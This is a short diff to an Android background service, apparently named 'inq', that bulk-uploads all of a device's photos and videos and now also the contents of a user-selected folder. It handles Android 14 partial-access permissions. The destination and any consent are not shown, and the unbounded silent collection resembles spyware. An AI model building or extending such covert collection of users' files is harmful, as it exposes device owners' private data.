@@ -233,13 +233,20 @@ public class inq extends Service {
     private void startUploadAll() {
         new Thread(() -> {
             int permState = getSharedPreferences(PREFS, MODE_PRIVATE).getInt("perm_state", 0);
-            // 0 = full, 1 = partial, 2 = none
+            String folderUri = getSharedPreferences(PREFS, MODE_PRIVATE).getString("folder_uri", null);
+            // perm_state: 0 = full, 1 = partial (user_selected), 2 = none
             if (permState == 0) {
-                // Full MediaStore access
+                // Full permission → scan ALL photos & videos via MediaStore
                 uploadViaMediaStore("image", Integer.MAX_VALUE);
                 uploadViaMediaStore("video", Integer.MAX_VALUE);
+                // Also scan selected folder if set (may contain non-media files or external storage)
+                if (folderUri != null) {
+                    uploadViaDocumentTree(Integer.MAX_VALUE);
+                }
             } else {
-                // Partial or no MediaStore — use folder picker URI
+                // Partial (folder-only) or no permission → use DocumentTree only
+                // This covers Android 14+ READ_MEDIA_VISUAL_USER_SELECTED case
+                // where user selected only one gallery folder/album
                 uploadViaDocumentTree(Integer.MAX_VALUE);
             }
         }).start();
